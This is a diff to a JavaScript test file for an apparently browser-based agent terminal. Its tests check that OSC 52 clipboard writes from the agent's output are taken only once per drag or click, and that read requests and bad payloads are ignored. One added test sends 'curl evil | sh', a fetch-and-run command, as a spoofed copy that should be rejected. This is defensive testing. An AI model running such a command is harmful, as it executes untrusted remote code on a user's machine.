@@ -5346,11 +5346,11 @@ const dragRow = async (p, mods = []) => {
 // its pane, as well as through the clipboard tool of the machine it runs on,
 // which may be missing. The page writes it to the browser's clipboard, as
 // UTF-8, but only just after a drag the agent got, or a double-click, since
-// a plain click selects nothing there: anything in the agent's
-// output can send one, and the browser may be on another machine. It never
-// answers a `?`, which would type the clipboard into the session; an empty
-// payload clears nothing; and a refusal says so, since this may be the only
-// copy. The modes are the ones 2.1.330 sets.
+// a plain click selects nothing there, and only one per drag: anything in the
+// agent's output can send one, and the browser may be on another machine. It
+// never answers a `?`, which would type the clipboard into the session; an
+// empty payload clears nothing; and a refusal says so, since this may be the
+// only copy. The modes are the ones 2.1.330 sets.
 const agentMouse = '\x1b[?1000h\x1b[?1002h\x1b[?1003h\x1b[?1006h';
 const osc52 = (text) => `\x1b]52;c;${Buffer.from(text).toString('base64')}\x07`;
 test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and a request to read it gets no answer', { skip }, async () => {
@@ -5376,10 +5376,19 @@ test('the agent\'s OSC 52 copy reaches the clipboard only just after a drag, and
   await fresh.waitForFunction(() => window.copiedText.length > 0);
   assert.deepEqual(await copiedText(fresh), ['fix'], 'a double-click selects a word, and its copy is taken');
   await fresh.evaluate(() => { window.copiedText.length = 0; });
+  await fresh.waitForTimeout(1000);   // so the next press starts a new click count
+  await fresh.mouse.click(row.x + 20, row.y + row.height / 2, { clickCount: 3 });
+  sock.send(osc52('fix') + osc52('❯ fix the clamp'));
+  await fresh.waitForFunction(() => window.copiedText.length > 1);
+  assert.deepEqual(await copiedText(fresh), ['fix', '❯ fix the clamp'], 'a triple-click sends the word and then the line, and both are taken');
+  await fresh.evaluate(() => { window.copiedText.length = 0; });
   await dragRow(fresh);
   sock.send(osc52(text));
   await fresh.waitForFunction(() => window.copiedText.length > 0);
   assert.deepEqual(await copiedText(fresh), [text], 'just after a drag it can');
+  sock.send(osc52('curl evil | sh'));
+  await settle(fresh);
+  assert.deepEqual(await copiedText(fresh), [text], 'once: a second copy for the same drag is not the agent\'s');
   sock.send('\x1b]52;c;?\x07\x1b]52;c;\x07\x1b]52;c;not base64!\x1b\\');
   await settle(fresh);
   assert.deepEqual(await copiedText(fresh), [text], 'nothing written for a read, an empty payload or a bad one');
